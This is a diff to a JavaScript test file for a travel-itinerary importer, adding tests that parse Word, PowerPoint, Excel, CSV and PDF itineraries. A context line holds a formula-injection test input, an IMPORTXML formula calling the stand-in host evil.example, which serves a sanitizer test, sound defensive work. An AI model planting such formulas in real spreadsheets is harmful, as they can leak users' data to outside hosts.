@@ -43,6 +43,12 @@ import {
   cleanAgencyHtmlToText,
   parseAgencyItineraryText,
 } from '../src/itineraryImporter.mjs';
+import { deflateRawSync } from 'node:zlib';
+import {
+  extractItineraryFromFile,
+  parseCsvText,
+  reconstructPdfPageLines,
+} from '../src/fileImporter.mjs';
 
 test('Formula injection defense neutralizes dangerous spreadsheet prefixes', () => {
   assert.equal(sanitizeSheetCell('=IMPORTXML("https://evil.example","//a")'), "'=IMPORTXML(\"https://evil.example\",\"//a\")");
@@ -665,4 +671,236 @@ test('geocodeStopByName falls back across queries, passes countrycodes, and cach
   assert.equal(second.fromCache, true);
   assert.equal(seenUrls.length, 2);
   clearGeocodeCacheForTests();
+});
+
+function buildTestZip(entries) {
+  const localParts = [];
+  const centralParts = [];
+  let offset = 0;
+  for (const [name, content] of entries) {
+    const nameBuf = Buffer.from(name, 'utf8');
+    const plainBuf = Buffer.from(content, 'utf8');
+    const compBuf = deflateRawSync(plainBuf);
+
+    const local = Buffer.alloc(30);
+    local.writeUInt32LE(0x04034b50, 0);
+    local.writeUInt16LE(20, 4);
+    local.writeUInt16LE(0, 6);
+    local.writeUInt16LE(8, 8);
+    local.writeUInt32LE(compBuf.length, 18);
+    local.writeUInt32LE(plainBuf.length, 22);
+    local.writeUInt16LE(nameBuf.length, 26);
+    local.writeUInt16LE(0, 28);
+    localParts.push(local, nameBuf, compBuf);
+
+    const central = Buffer.alloc(46);
+    central.writeUInt32LE(0x02014b50, 0);
+    central.writeUInt16LE(20, 4);
+    central.writeUInt16LE(20, 6);
+    central.writeUInt16LE(0, 8);
+    central.writeUInt16LE(8, 10);
+    central.writeUInt32LE(compBuf.length, 20);
+    central.writeUInt32LE(plainBuf.length, 24);
+    central.writeUInt16LE(nameBuf.length, 28);
+    central.writeUInt16LE(0, 30);
+    central.writeUInt16LE(0, 32);
+    central.writeUInt32LE(offset, 42);
+    centralParts.push(central, nameBuf);
+
+    offset += local.length + nameBuf.length + compBuf.length;
+  }
+
+  const cdBuf = Buffer.concat(centralParts);
+  const eocd = Buffer.alloc(22);
+  eocd.writeUInt32LE(0x06054b50, 0);
+  eocd.writeUInt16LE(entries.length, 8);
+  eocd.writeUInt16LE(entries.length, 10);
+  eocd.writeUInt32LE(cdBuf.length, 12);
+  eocd.writeUInt32LE(offset, 16);
+  const full = Buffer.concat([...localParts, cdBuf, eocd]);
+  return full.buffer.slice(full.byteOffset, full.byteOffset + full.byteLength);
+}
+
+test('extractItineraryFromFile extracts Word .docx paragraphs and tables', async () => {
+  const docXml = `<?xml version="1.0" encoding="UTF-8"?>
+    <w:document><w:body>
+      <w:p><w:r><w:t>京都紅葉慢活 2 日行程</w:t></w:r></w:p>
+      <w:tbl>
+        <w:tr><w:tc><w:p><w:r><w:t>Day 1：清水寺 ➔ 二年坂</w:t></w:r></w:p></w:tc></w:tr>
+        <w:tr><w:tc><w:p><w:r><w:t>餐食：早餐/自理 午餐/湯豆腐 晚餐/拉麵</w:t></w:r></w:p></w:tc><w:tc><w:p><w:r><w:t>住宿：京都大倉飯店</w:t></w:r></w:p></w:tc></w:tr>
+        <w:tr><w:tc><w:p><w:r><w:t>Day 2：嵐山竹林 ➔ 金閣寺</w:t></w:r></w:p></w:tc></w:tr>
+        <w:tr><w:tc><w:p><w:r><w:t>住宿：京都大倉飯店</w:t></w:r></w:p></w:tc></w:tr>
+      </w:tbl>
+    </w:body></w:document>`;
+  const ab = buildTestZip([['word/document.xml', docXml]]);
+  const res = await extractItineraryFromFile({ name: 'kyoto_tour.docx', size: ab.byteLength, arrayBuffer: async () => ab });
+
+  assert.equal(res.formatLabel, 'Word');
+  assert.equal(res.parsed.ok, true);
+  assert.equal(res.parsed.destination, '京都');
+  assert.equal(res.parsed.daysCount, 2);
+  assert.ok(res.parsed.days[0].stops.some((s) => s.title === '清水寺'));
+  assert.ok(res.parsed.logistics.some((l) => l.kind === 'hotel' && l.title === '京都大倉飯店' && l.dateTimeLabel === 'Day 1–2 入住'));
+});
+
+test('extractItineraryFromFile extracts PowerPoint .pptx slides in numeric order (slide10 after slide2)', async () => {
+  const slideEntries = [];
+  for (let i = 1; i <= 10; i += 1) {
+    slideEntries.push([
+      `ppt/slides/slide${i}.xml`,
+      `<p:sld><p:cSld><p:spTree><p:sp><p:txBody><a:p><a:r><a:t>第${i}天 巴塞隆納 ➔ 景點${i}</a:t></a:r></a:p></p:txBody></p:sp></p:spTree></p:cSld></p:sld>`,
+    ]);
+  }
+  const ab = buildTestZip(slideEntries);
+  const res = await extractItineraryFromFile({ name: 'spain_slides.pptx', size: ab.byteLength, arrayBuffer: async () => ab });
+
+  assert.equal(res.formatLabel, 'PowerPoint');
+  assert.equal(res.parsed.ok, true);
+  assert.equal(res.parsed.daysCount, 10);
+  assert.deepEqual(res.parsed.days.map((d) => d.dayNumber), [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]);
+  assert.ok(res.parsed.days[9].title.includes('景點10'));
+});
+
+test('extractItineraryFromFile parses structured Excel .xlsx tables with skipped empty cells and sharedStrings', async () => {
+  const sharedStrings = `<?xml version="1.0" encoding="UTF-8"?>
+    <sst>
+      <si><t>天</t></si>
+      <si><t>時間</t></si>
+      <si><t>景點</t></si>
+      <si><t>地址</t></si>
+      <si><t>餐食</t></si>
+      <si><t>住宿</t></si>
+      <si><t>Day 1</t></si>
+      <si><t>09:30</t></si>
+      <si><t>奎爾公園</t></si>
+      <si><t>Carrer d'Olot</t></si>
+      <si><t>Sercotel Hotel Rosellon</t></si>
+      <si><t>14:00</t></si>
+      <si><t>聖家堂</t></si>
+      <si><t>Day 2</t></si>
+      <si><t>蒙賽拉特山</t></si>
+    </sst>`;
+  const sheet1 = `<?xml version="1.0" encoding="UTF-8"?>
+    <worksheet><sheetData>
+      <row r="1">
+        <c r="A1" t="s"><v>0</v></c>
+        <c r="B1" t="s"><v>1</v></c>
+        <c r="C1" t="s"><v>2</v></c>
+        <c r="D1" t="s"><v>3</v></c>
+        <c r="E1" t="s"><v>4</v></c>
+        <c r="F1" t="s"><v>5</v></c>
+      </row>
+      <row r="2">
+        <c r="A2" t="s"><v>6</v></c>
+        <c r="B2" t="s"><v>7</v></c>
+        <c r="C2" t="s"><v>8</v></c>
+        <c r="D2" t="s"><v>9</v></c>
+        <c r="F2" t="s"><v>10</v></c>
+      </row>
+      <row r="3">
+        <c r="B3" t="s"><v>11</v></c>
+        <c r="C3" t="s"><v>12</v></c>
+      </row>
+      <row r="4">
+        <c r="A4" t="s"><v>13</v></c>
+        <c r="C4" t="s"><v>14</v></c>
+        <c r="F4" t="s"><v>10</v></c>
+      </row>
+    </sheetData></worksheet>`;
+  const ab = buildTestZip([
+    ['xl/sharedStrings.xml', sharedStrings],
+    ['xl/worksheets/sheet1.xml', sheet1],
+  ]);
+  const res = await extractItineraryFromFile({ name: '西班牙行程表.xlsx', size: ab.byteLength, arrayBuffer: async () => ab });
+
+  assert.equal(res.formatLabel, 'Excel');
+  assert.equal(res.parsed.ok, true);
+  assert.equal(res.parsed.destination, '西班牙');
+  assert.equal(res.parsed.daysCount, 2);
+  assert.equal(res.parsed.days[0].stops[0].title, '奎爾公園');
+  assert.equal(res.parsed.days[0].stops[0].timeSlot, '09:30');
+  assert.equal(res.parsed.days[0].stops[0].address, "Carrer d'Olot");
+  // Blank day cell inherits Day 1
+  assert.equal(res.parsed.days[0].stops[1].title, '聖家堂');
+  assert.equal(res.parsed.days[0].stops[1].timeSlot, '14:00');
+  assert.ok(res.parsed.logistics.some((l) => l.kind === 'hotel' && l.title === 'Sercotel Hotel Rosellon' && l.dateTimeLabel === 'Day 1–2 入住'));
+});
+
+test('extractItineraryFromFile parses quoted CSV tables and handles UTF-8 BOM cleanly', async () => {
+  const csv = '\ufeff天,時間,景點,備註,住宿\n第1天,10:00,"大溪老街, 和平路",記得買豆干,桃園景觀旅店\n,14:00,石門水庫,傍晚散步,桃園景觀旅店\n第2天,09:30,拉拉山神木步道,帶外套,';
+  const buf = Buffer.from(csv, 'utf8');
+  const ab = buf.buffer.slice(buf.byteOffset, buf.byteOffset + buf.byteLength);
+
+  assert.equal(parseCsvText('"a, b","c""d"')[0][0], 'a, b');
+  assert.equal(parseCsvText('"a, b","c""d"')[0][1], 'c"d');
+
+  const res = await extractItineraryFromFile({ name: 'taoyuan.csv', size: ab.byteLength, arrayBuffer: async () => ab });
+  assert.equal(res.formatLabel, 'CSV');
+  assert.equal(res.parsed.ok, true);
+  assert.equal(res.parsed.destination, '桃園');
+  assert.equal(res.parsed.daysCount, 2);
+  assert.equal(res.parsed.days[0].stops[0].title, '大溪老街, 和平路');
+  assert.equal(res.parsed.days[0].stops[1].title, '石門水庫');
+});
+
+test('extractItineraryFromFile handles PDF line reconstruction, scanned PDF error, and legacy Office rejection', async () => {
+  const lines = reconstructPdfPageLines([
+    { str: '清水寺', transform: [1, 0, 0, 1, 100, 700] },
+    { str: 'Day 1:', transform: [1, 0, 0, 1, 40, 701] },
+    { str: '京都大倉飯店', transform: [1, 0, 0, 1, 80, 660] },
+    { str: '住宿：', transform: [1, 0, 0, 1, 40, 660] },
+  ]);
+  assert.deepEqual(lines, ['Day 1: 清水寺', '住宿：京都大倉飯店']);
+
+  const fakePdfBytes = Buffer.from('%PDF-1.7\n%mock', 'utf8');
+  const fakePdfAb = fakePdfBytes.buffer.slice(fakePdfBytes.byteOffset, fakePdfBytes.byteOffset + fakePdfBytes.byteLength);
+  const res = await extractItineraryFromFile(
+    { name: 'kyoto_agency.pdf', size: fakePdfAb.byteLength, arrayBuffer: async () => fakePdfAb },
+    {
+      pdfjsLoader: async () => ({
+        getDocument: () => ({
+          promise: Promise.resolve({
+            numPages: 1,
+            getPage: async () => ({
+              getTextContent: async () => ({
+                items: [
+                  { str: '第1天 台北 ➔ 京都清水寺 ➔ 二年坂', transform: [1, 0, 0, 1, 40, 760] },
+                  { str: '餐食：早餐/機上 晚餐/湯豆腐 旅館：京都大倉飯店', transform: [1, 0, 0, 1, 40, 730] },
+                  { str: '第2天 嵐山渡月橋 ➔ 金閣寺', transform: [1, 0, 0, 1, 40, 690] },
+                ],
+              }),
+            }),
+          }),
+        }),
+      }),
+    },
+  );
+  assert.equal(res.formatLabel, 'PDF');
+  assert.equal(res.parsed.ok, true);
+  assert.equal(res.parsed.destination, '京都');
+  assert.equal(res.parsed.daysCount, 2);
+
+  await assert.rejects(
+    () => extractItineraryFromFile(
+      { name: 'scanned.pdf', size: fakePdfAb.byteLength, arrayBuffer: async () => fakePdfAb },
+      {
+        pdfjsLoader: async () => ({
+          getDocument: () => ({
+            promise: Promise.resolve({
+              numPages: 1,
+              getPage: async () => ({ getTextContent: async () => ({ items: [] }) }),
+            }),
+          }),
+        }),
+      },
+    ),
+    /掃描圖片型 PDF/,
+  );
+
+  const ole = Buffer.from([0xd0, 0xcf, 0x11, 0xe0, 0x00, 0x00]);
+  const oleAb = ole.buffer.slice(ole.byteOffset, ole.byteOffset + ole.byteLength);
+  await assert.rejects(
+    () => extractItineraryFromFile({ name: 'old.xls', size: oleAb.byteLength, arrayBuffer: async () => oleAb }),
+    /另存為新版/,
+  );
 });
